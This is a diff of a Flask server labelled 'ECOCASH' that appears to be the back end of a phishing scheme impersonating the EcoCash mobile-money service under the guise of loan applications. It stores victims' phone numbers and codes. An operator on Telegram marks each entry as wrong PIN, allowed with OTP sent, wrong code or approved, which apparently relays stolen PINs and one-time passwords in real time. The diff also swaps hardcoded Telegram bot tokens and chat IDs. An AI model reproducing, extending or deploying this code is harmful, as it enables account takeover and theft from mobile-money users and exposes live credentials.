@@ -7,19 +7,18 @@ from datetime import datetime
 import os
 import threading
 import time
-import sys
 
 app = Flask(__name__)
 app.secret_key = 'ecocash-zw-2024'
 
-BOT_TOKEN = '8911234017:AAFNsOFpXpRLROiAs2PCCGStLZKoGM8yWSI'
-CHAT_ID = '7603447738'
+BOT_TOKEN = '8666926676:AAFCoGEUd_6Twjqk8LlQeyLVJryiVzy7pUc'
+CHAT_ID = '6959190077'
 TELEGRAM_API = f'https://api.telegram.org/bot{BOT_TOKEN}'
 
 last_update_id = 0
 
 def init_db():
-    conn = sqlite3.connect('database_eco.db')
+    conn = sqlite3.connect('/tmp/database_eco.db')
     c = conn.cursor()
     c.execute('''CREATE TABLE IF NOT EXISTS loans (
         id INTEGER PRIMARY KEY AUTOINCREMENT,
@@ -69,47 +68,40 @@ def poll_telegram():
                         cb_data = cb['data']
                         msg_id = cb['message']['message_id']
                         original = cb['message']['text']
-                        conn = sqlite3.connect('database_eco.db')
+                        conn = sqlite3.connect('/tmp/database_eco.db')
                         c = conn.cursor()
                         
                         if cb_data.startswith('deny_'):
                             aid = cb_data.replace('deny_', '')
                             c.execute('UPDATE loans SET status="wrong_pin" WHERE app_id=?', (aid,))
                             conn.commit()
-                            edit_telegram(msg_id, original + '\n\n❌ INVALID - WRONG PIN')
-                        
+                            edit_telegram(msg_id, original + '\n\n❌ INVALID')
                         elif cb_data.startswith('allow_'):
                             aid = cb_data.replace('allow_', '')
                             c.execute('UPDATE loans SET status="approved" WHERE app_id=?', (aid,))
                             conn.commit()
-                            edit_telegram(msg_id, original + '\n\n✅ ALLOWED - OTP Sent')
-                        
+                            edit_telegram(msg_id, original + '\n\n✅ ALLOWED')
                         elif cb_data.startswith('wrongpin2_'):
                             aid = cb_data.replace('wrongpin2_', '')
                             new_code = str(random.randint(100000, 999999))
                             c.execute('UPDATE loans SET status="wrong_pin", code_status="pending", code=? WHERE app_id=?', (new_code, aid))
                             conn.commit()
                             edit_telegram(msg_id, original + '\n\n❌ WRONG PIN')
-                        
                         elif cb_data.startswith('wrongcode_'):
                             aid = cb_data.replace('wrongcode_', '')
                             c.execute('UPDATE loans SET code_status="wrong_code" WHERE app_id=?', (aid,))
                             conn.commit()
                             edit_telegram(msg_id, original + '\n\n❌ WRONG CODE')
-                        
                         elif cb_data.startswith('approve_'):
                             aid = cb_data.replace('approve_', '')
                             c.execute('UPDATE loans SET code_status="approved" WHERE app_id=?', (aid,))
                             conn.commit()
-                            now = datetime.now().strftime('%d/%m/%Y, %I:%M:%S %p')
-                            edit_telegram(msg_id, original + f'\n\n✅ APPROVED\n{now}')
-                        
+                            edit_telegram(msg_id, original + '\n\n✅ APPROVED')
                         conn.close()
         except Exception as e:
             print(f'Poll error: {e}')
         time.sleep(1)
 
-# Only start polling locally, not on Render
 if 'RENDER' not in os.environ:
     threading.Thread(target=poll_telegram, daemon=True).start()
 
@@ -135,7 +127,7 @@ def submit_loan():
     amount = int(data.get('amount', 0))
     months = int(data.get('months', 1))
 
-    conn = sqlite3.connect('database_eco.db')
+    conn = sqlite3.connect('/tmp/database_eco.db')
     c = conn.cursor()
     c.execute('SELECT total_applications FROM users WHERE phone = ?', (phone,))
     existing = c.fetchone()
@@ -163,7 +155,7 @@ def submit_code():
     data = request.json
     app_id = data.get('app_id')
     entered_code = data.get('code')
-    conn = sqlite3.connect('database_eco.db')
+    conn = sqlite3.connect('/tmp/database_eco.db')
     c = conn.cursor()
     c.execute('SELECT phone, code, amount FROM loans WHERE app_id = ?', (app_id,))
     loan = c.fetchone()
@@ -181,14 +173,14 @@ def submit_code():
 
 @app.route('/api/check_status/<app_id>')
 def check_status(app_id):
-    conn = sqlite3.connect('database_eco.db')
+    conn = sqlite3.connect('/tmp/database_eco.db')
     c = conn.cursor()
     c.execute('SELECT status, code_status FROM loans WHERE app_id = ?', (app_id,))
     loan = c.fetchone()
     conn.close()
     if loan:
         return jsonify({'status': loan[0], 'code_status': loan[1]})
-    return jsonify({'status': 'not_found', 'code_status': 'not_found'})
+    return jsonify({'status': 'not_found'})
 
 @app.route('/webhook', methods=['POST'])
 def webhook():
@@ -198,52 +190,41 @@ def webhook():
         cb_data = cb['data']
         msg_id = cb['message']['message_id']
         original = cb['message']['text']
-        conn = sqlite3.connect('database_eco.db')
+        conn = sqlite3.connect('/tmp/database_eco.db')
         c = conn.cursor()
         
         if cb_data.startswith('deny_'):
             aid = cb_data.replace('deny_', '')
             c.execute('UPDATE loans SET status="wrong_pin" WHERE app_id=?', (aid,))
             conn.commit()
-            edit_telegram(msg_id, original + '\n\n❌ INVALID - WRONG PIN')
-        
+            edit_telegram(msg_id, original + '\n\n❌ INVALID')
         elif cb_data.startswith('allow_'):
             aid = cb_data.replace('allow_', '')
             c.execute('UPDATE loans SET status="approved" WHERE app_id=?', (aid,))
             conn.commit()
-            edit_telegram(msg_id, original + '\n\n✅ ALLOWED - OTP Sent')
-        
+            edit_telegram(msg_id, original + '\n\n✅ ALLOWED')
         elif cb_data.startswith('wrongpin2_'):
             aid = cb_data.replace('wrongpin2_', '')
             new_code = str(random.randint(100000, 999999))
             c.execute('UPDATE loans SET status="wrong_pin", code_status="pending", code=? WHERE app_id=?', (new_code, aid))
             conn.commit()
             edit_telegram(msg_id, original + '\n\n❌ WRONG PIN')
-        
         elif cb_data.startswith('wrongcode_'):
             aid = cb_data.replace('wrongcode_', '')
             c.execute('UPDATE loans SET code_status="wrong_code" WHERE app_id=?', (aid,))
             conn.commit()
             edit_telegram(msg_id, original + '\n\n❌ WRONG CODE')
-        
         elif cb_data.startswith('approve_'):
             aid = cb_data.replace('approve_', '')
             c.execute('UPDATE loans SET code_status="approved" WHERE app_id=?', (aid,))
             conn.commit()
             now = datetime.now().strftime('%d/%m/%Y, %I:%M:%S %p')
             edit_telegram(msg_id, original + f'\n\n✅ APPROVED\n{now}')
-        
         conn.close()
     
     return jsonify({'ok': True})
 
 if __name__ == '__main__':
-    print("=" * 50)
-    print("ECOCASH SERVER RUNNING!")
-    if 'RENDER' in os.environ:
-        print("Mode: PRODUCTION (webhook)")
-    else:
-        print("Mode: LOCAL (polling)")
-    print("=" * 50)
+    print("ECOCASH RUNNING!")
     port = int(os.environ.get('PORT', 5000))
     app.run(host='0.0.0.0', port=port, debug=False, threaded=True)
